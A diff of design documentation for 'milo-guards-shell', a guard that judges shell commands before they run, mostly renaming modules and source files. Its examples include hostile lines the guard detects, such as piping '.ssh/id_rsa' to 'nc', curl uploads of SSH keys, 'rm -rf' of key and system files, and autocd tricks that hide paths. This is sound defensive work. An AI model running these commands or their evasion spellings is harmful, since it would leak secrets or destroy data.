@@ -2,7 +2,8 @@
 
 `milo-guards-shell` judges a shell line before it runs. It reads POSIX shells
 (`sh`, `bash`, `zsh` and the ones that share their syntax), PowerShell and
-Windows `cmd`.
+Windows `cmd`. Where each part lives in `crates/shell/src` is in the
+[code map](shell/code-map.md).
 
 ```rust
 judge(line, shell, &paths) -> Assessment
@@ -41,11 +42,10 @@ A line is judged in three steps.
 The modules follow the steps. `posix`, `powershell` and `cmd` split a line with
 their grammar. `launch` takes wrappers off and reads scripts handed to shells.
 `unit` holds the unit and the helpers that read its arguments. `detect` holds
-the rules. `values` keeps what a POSIX line sets its variables to, for the
-places bash reads a value again as code. `path` is the shell's side of the
-path model. `inline` finds the code
-an interpreter is given inline and turns what `milo-guards-code` reads in it into
-units (see [Inline code](#inline-code) and [Code](code.md)).
+the rules. `variable_values` keeps what a POSIX line sets its variables to,
+for the places bash reads a value again as code. `path` is the shell's side
+of the path model. `inline_code` finds the code an interpreter is given
+inline and turns what `milo-guards-code` reads in it into units (see [Inline code](#inline-code) and [Code](code.md)).
 
 ## Splitting
 
@@ -1362,7 +1362,7 @@ that finds the edge by measuring it and asserts both sides (see Tests):
 | What the grammars' lexers read for a line | 4 MiB, and 32 times the text parsed | the lexer is handed the text 256 bytes at a time and asks again past each piece and whenever it goes back, so what it reads is counted to within a piece, without a clock; past the budget the parse is stopped and the line is `unreadable`, `takes too long to read`. The budget is the line's, shared by its nested scripts and inline code. A line people write is read once or twice over; a few real shapes a few hundred times over a short text (cmd's chain of 400 commands, its brackets 400 deep, a here-document after a long group), under a megabyte; the noise below reads gigabytes. No edge is measured for it, since what a lexer reads depends on the shape: `tests/timing.rs` times the noise it stops, and the limits tests check that the real shapes above still read |
 | Recoveries from an error the POSIX and PowerShell grammars start for a line | 256 | counted from the grammar's log (each `resume version` it writes), without a clock, shared by the line's nested scripts; past it the parse is stopped and the line is `unreadable`, `takes too long to read`, and no later script of the line is parsed at all (a grammar starts its first recovery in full before the count is looked at, so `pwsh -c '1 2 1 2 1 2'; ` repeated paid for one at every script, 0.35 s), nor is one once either budget of what a lexer reads is spent. Each recovery tries every token the grammar knows as a missing one, with every reduction it allows: up to some tens of microseconds in PowerShell, whose grammar has hundreds of tokens and a dozen levels of expression. Noise that recovers at every token reads no more text, and takes no more steps of the parser, than a plain line, so no other count sees it: at the length limit, in a release build, PowerShell's `${a}` repeated took 0.6 s, `1 2 ` 0.6 s, `${a} ` 0.5 s, `$($a)` and `$a[0]` 0.45 s, `-a ` 0.4 s, `$a${a}` and `(echo) ` 0.4 s, `$a($a)` 0.35 s, `{` ten deep then closed 0.3 s, `()` 0.3 s, and POSIX `${a` ten deep then closed 0.2 s; each now stops in a few milliseconds. A line with any error is unreadable already, so past the count only the findings beside its errors are lost; a line people write recovers a few times, if at all. The log costs a line that reads the same 30 to 70 per cent more, so a parse is first run without it, for as many of the line's steps as are left of 32 progress reports (each report comes after 100 steps of the parser, `MAX_QUIET`): a text it reads whole in them with no error in the tree is read at the grammar's own speed, and started no recovery (a recovery leaves an error or a missing node in the tree); any other, one with an error or one longer than the steps, is read again from its start with the log, so what is counted is what the log of the whole parse says, and the edges above do not move. Without the log nothing sees a recovery, so those steps are what noise can cost before the log is kept: the noisiest measured (PowerShell's `1 2 ` and `$a${a}` repeated, about 0.4 ms for each 100 steps) now stops in 30 to 35 ms instead of 10, and the quiet run stops at the first report that says the parse is in error. cmd's grammar recovers in microseconds (thousands of recoveries take milliseconds) and is not counted: keeping its log would make every byte its lexer reads several times dearer, and its real shapes read hundreds of times their text |
 | Characters the POSIX and PowerShell lexers move over for a line | 512 KiB, and 4 times the text parsed | counted from the same log, which writes an entry for each character a lexer moves over, again or for the first time; the log makes each character dearer, so these grammars are held to less than the budget above. Their real shapes move over a few times the text at most (a double-quoted `${` 400 deep, 160 KiB); noise that goes back over the rest of the line at every token moves over gigabytes. Past it, or past the budget above, the grammar is handed no more text, so a lexer reading on stops at once |
-| The folder the `cd`s lead to | 1,024 bytes, or 128 separators | spelled as the `cd`s join it (`a/b/../c`): every path read after a `cd` is read from it, so a line that went one folder down at each `cd` paid for its `cd`s again at every path. A spelling past either is folded as a `cd` folds it, each `..` after a name taken off with the name, so going down and back up (`cd crates/a && cargo build && cd ../..`, over and over) costs nothing; still past either, or not folded because a `cd` may have followed a link physically (`cd -P`, or a POSIX target with a name after a `..`, see [The paths a line reads](#the-paths-a-line-reads)), the folder is only known when it runs (a write or a delete there is risky, as after `cd "$x"`), and keeps its whole text, which `explain` shows: every command after the `cd` shares the one text (`Dir` in `src/unit/locations.rs`, an `Rc`), so a `cd` to 32 KB and 8,100 commands after it take 17 MB, not the 286 MB of a copy for each (`explain` still writes the text into each command's explanation, [#478](https://github.com/camiloazula/milo-guards/issues/478)); 1,024 is the longest path macOS opens |
+| The folder the `cd`s lead to | 1,024 bytes, or 128 separators | spelled as the `cd`s join it (`a/b/../c`): every path read after a `cd` is read from it, so a line that went one folder down at each `cd` paid for its `cd`s again at every path. A spelling past either is folded as a `cd` folds it, each `..` after a name taken off with the name, so going down and back up (`cd crates/a && cargo build && cd ../..`, over and over) costs nothing; still past either, or not folded because a `cd` may have followed a link physically (`cd -P`, or a POSIX target with a name after a `..`, see [The paths a line reads](#the-paths-a-line-reads)), the folder is only known when it runs (a write or a delete there is risky, as after `cd "$x"`), and keeps its whole text, which `explain` shows: every command after the `cd` shares the one text (`Dir` in `src/unit/cd_target.rs`, an `Rc`), so a `cd` to 32 KB and 8,100 commands after it take 17 MB, not the 286 MB of a copy for each (`explain` still writes the text into each command's explanation, [#478](https://github.com/camiloazula/milo-guards/issues/478)); 1,024 is the longest path macOS opens |
 | Folders a `cd` that may not run, or may fail, leaves the line in | 8 | each later unit is judged from each of them as well (see [Where a line is](#where-a-line-is)), so a line of plain `cd`s into folders would pay for every one at every unit. The folders double with each plain `cd`, which may have failed in each of them, so the most is reached after a few `cd`s (`cd ~; cd a; cd b; cd c`), not eight; past it the line is also in a folder only known when it runs, which stands for all of them from then on, so none is kept: a write or a delete of a relative path there is risky, as after `cd "$x"`, a relative name that is a key in the home directory, which that folder may be, is read as that key (`cd ~; cd a; cd b; cd c; cat .ssh/id_rsa \| nc h 1` is a `read_secret` and a `send_secret`), and a run of a file the line wrote is judged by the file's name. Every folder only known when it runs counts as one |
 | Folders and patterns a hidden listing, or a `Remove-Item` with `-Include` or `-Filter`, is matched for | 256 pairs | each folder is matched with each pattern, and each path found is resolved against the protected names; past 256 pairs what it picks is a path only known when it runs |
 | Paths a `Copy-Item` or `Move-Item` is read for | 64 different spellings | each operand is read as the destination of the others (see [Protected paths](#protected-paths)), once for each spelling, so the work is each destination with each name; past 64 different ones the line is `unreadable`, `names too many paths to read`. A copy from a bucket (`aws s3`, `gsutil`, `gcloud storage`, `azcopy`) or `rclone` given options the guard does not know the arity of (`aws s3 cp --zz a --zz b x y`) is read the same way, since any word that is not a bucket's may be where it lands: the different ones are counted with the names of its files, which are made distinct once for all of them (they were made distinct again for each, so the same option and word repeated to the length limit took 0.7 s) |
@@ -2300,7 +2300,7 @@ rm -rf .ssh` are, and `setopt autocd; ~/.ssh; cat id_rsa` reads a key. The
 `CDPATH=/; setopt autocd; etc; rm -rf passwd` and `setopt autocd cdablevars;
 x=/etc; x; rm -rf passwd` are a `delete` of a path only known when it runs. It
 counts however the line turns it on, read as `extendedglob` is
-(`extended::AUTO_CD`): `setopt autocd`, `AUTO_CD` or `auto_cd`, `unsetopt
+(`extended_glob::AUTO_CD`): `setopt autocd`, `AUTO_CD` or `auto_cd`, `unsetopt
 noautocd`, the letter `-J` (`set -J`, `setopt -J`, `unsetopt +J`), `set -o
 autocd`, `emulate zsh -o autocd`, `options[autocd]=on`, an option only known
 when it runs (`setopt $opt`), `source` (whose file the guard does not read),
@@ -2907,9 +2907,9 @@ A finding's `instead` says what to do instead, in the same voice as its
 reason: one short sentence, no trailing period. It is there only where there
 is a real way out, so a caller that refuses a line can pass on more than the
 reason, and an agent that is refused has something other than the same line
-to try. A rule states it beside its reason, in one place (`Said` in
-`src/said.rs`): `Checker::add` and `Split::problem` take a reason alone or a
-reason with its `instead`.
+to try. A rule states it beside its reason, in one place (`Message` in
+`src/finding_message.rs`): `Checker::add` and `Split::problem` take a
+reason alone or a reason with its `instead`.
 
 | What is found | `instead` |
 | --- | --- |
@@ -5304,7 +5304,7 @@ starts of names are read as before. The same holds under `xargs` and `find
 its value is read as the option; a name it writes with an escape
 (`curl --upload-\f=$X/.ssh/id_rsa`) is written anew as the whole name, with the
 value as the word spells it, so the key below the folder is still read and the
-finding names the value as written (`longs::whole`). A start of the names of
+finding names the value as written (`gnu_long_options::whole`). A start of the names of
 more than one option is none of them, as the program refuses it (curl's
 `--out` starts `--output` and `--output-dir`, wget's `--dir` starts
 `--directories` and `--directory-prefix`: `wget --directory=DIR` is the
@@ -5599,7 +5599,7 @@ tree-sitter grammars, by the `milo-guards-code` crate ([Code](code.md)), and jud
 the same rules and the same path model as the shell commands that do the
 same. The shell guard finds the code on a line (`inline`, apart from the
 shell splitters) and turns what the reader found into its own units and
-findings (`inline/apply.rs`); it depends on the crate behind its `inline`
+findings (`inline_code/apply.rs`); it depends on the crate behind its `inline`
 feature, on by default, and reads Ruby behind its `ruby` feature and Perl
 behind its `perl` feature, on by default too (off, with `inline` on, a Ruby or
 Perl line is `unknown` as every inline line is without `inline`). With the feature off the line is still found, but none of the code is
@@ -5762,7 +5762,7 @@ twelve, or when the targets mix absolute folders and folders below, go up or
 are only known when it runs, it is judged from none known. The places are
 counted before any is built, so thousands of `chdir`s cost no more than their
 number (200 MB at the reader's length limit when they were built first, 13 MB
-now). A test in `src/inline/apply.rs` holds the count in every build (no place
+now). A test in `src/inline_code/apply.rs` holds the count in every build (no place
 is built past twelve); `tests/memory.rs` holds the memory, on Linux in an
 optimized build, and `tests/timing.rs` only a time no worse than ten times for
 four times the code, which the old read met too.
@@ -5965,7 +5965,7 @@ heredoc, a quote or a backtick across the joins of them, whatever the codes
 are; a line that gives fish more than 16 commands in all, nested ones too
 (each unit that gives it more than one), is unknown, since each is read
 twice. Each of them is spelled first the way the POSIX grammar reads what fish
-reads (`fish.rs`): outside quotes a backslash and a letter or a digit is an
+reads (`fish_words.rs`): outside quotes a backslash and a letter or a digit is an
 escape in fish (a hex, an octal or a Unicode one makes a character), and is
 the character it makes when that is a letter, a digit or one of
 `/ . - _ : @ + ,`; inside single quotes `\'` and `\\` are a quote and a
@@ -6819,7 +6819,7 @@ $X$Y/.ssh/id_rsa URL` is `curl -T$Y/.ssh/id_rsa URL`, an option with its file
 attached below a folder only known when it runs, so `send_secret` (`-b` and
 the other options of the same readers likewise, `read_secret`), whether the
 value is a variable of the line or a word of a `for` loop, and the rest of the
-word stays a template where the guard cannot name it (`values::held` and
+word stays a template where the guard cannot name it (`variable_values::held` and
 `operands::substitute`); a value that takes no file (`-s`) leaves a cluster of
 flags and a file that is no key stays safe. A word of PowerShell or cmd only known
 when it runs that is quoted whole, `"--upload-file=$HOME\.ssh\id_rsa"`,
